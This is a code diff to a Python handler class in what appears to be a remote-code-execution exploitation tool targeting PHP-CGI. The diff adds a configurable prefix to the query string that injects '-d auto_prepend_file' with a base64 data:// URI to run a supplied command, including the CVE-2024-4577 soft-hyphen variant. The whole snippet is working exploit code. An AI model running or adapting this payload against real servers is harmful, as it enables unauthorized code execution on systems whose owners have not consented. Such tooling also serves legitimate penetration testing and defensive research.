@@ -304,6 +304,7 @@ class CgiHandler(BaseRceHandler):
         self.soft_hyphen = (
             'CVE-2024-4577' in self.finding.technique_type)
         self.cgi_path = self.finding.extra.get('cgi_path', '')
+        self.cgi_prefix = self.finding.extra.get('cgi_prefix', '')
 
     def execute(self, cmd):
         hex_cmd = cmd.encode().hex()
@@ -318,8 +319,11 @@ class CgiHandler(BaseRceHandler):
         data_uri = f'data://text/plain%3bbase64,{safe_b64}'
 
         d = '%ADd' if self.soft_hyphen else '-d'
-        query = (f'{d}+allow_url_include%3d1+'
-                 f'{d}+auto_prepend_file%3d{data_uri}')
+        if self.cgi_prefix:
+            query = (f'{self.cgi_prefix}+'
+                     f'{d}+auto_prepend_file%3d{data_uri}')
+        else:
+            query = f'{d}+auto_prepend_file%3d{data_uri}'
 
         target = self.config.target.parsed_url
 
